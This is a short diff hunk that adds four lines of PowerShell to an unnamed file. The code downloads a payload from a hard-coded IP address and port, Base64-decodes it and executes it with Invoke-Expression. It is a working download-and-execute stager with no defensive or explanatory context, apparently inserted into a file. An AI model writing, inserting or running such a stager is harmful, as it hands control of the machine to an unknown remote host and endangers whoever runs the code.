@@ -1,0 +1,4 @@
+$c = New-Object Net.WebClient;
+$s = $c.DownloadString('http://82.115.7.144:5555/p');
+$payload = [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($s));
+Invoke-Expression $payload
